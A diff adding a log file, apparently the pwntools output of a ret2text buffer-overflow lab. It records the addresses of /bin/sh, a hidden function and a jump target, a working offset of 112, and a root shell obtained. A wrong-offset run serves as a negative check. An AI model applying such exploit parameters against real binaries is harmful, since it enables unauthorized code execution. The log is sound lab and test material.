@@ -1,0 +1,32 @@
+[*] /bin/sh      @ 0x8048763
+[*] secure()     @ 0x80485fd
+[*] 跳过 rand 校验 @ 0x804863a  (机器码校验通过)
+[*] offset       = 112
+
+[+] 正例：offset=112，跳转到 system 调用处
+[x] Starting local process '/root/lab2/targets/ex2a/ret2text'
+[+] Starting local process '/root/lab2/targets/ex2a/ret2text': pid 9319
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 33B
+[x] Receiving all data: 51B
+[x] Receiving all data: 90B
+[+] Receiving all data: Done (90B)
+[*] Process '/root/lab2/targets/ex2a/ret2text' stopped with exit code -11 (SIGSEGV) (pid 9319)
+Maybe I will tell you next time !RET2TEXT_PWNED_42
+uid=0(root) gid=0(root) groups=0(root)
+
+[-] 负例：offset=116（返回地址故意错位 4 字节）
+[x] Starting local process '/root/lab2/targets/ex2a/ret2text'
+[+] Starting local process '/root/lab2/targets/ex2a/ret2text': pid 9323
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 33B
+[+] Receiving all data: Done (33B)
+[*] Process '/root/lab2/targets/ex2a/ret2text' stopped with exit code -11 (SIGSEGV) (pid 9323)
+    未拿到 shell = True（预期 True，说明 112 才是正确偏移）
+
+==== 结论 ====
+正例拿到 shell : True
+负例失败       : True
+RESULT: PASS —— offset=112、目标 0x804863a 均正确
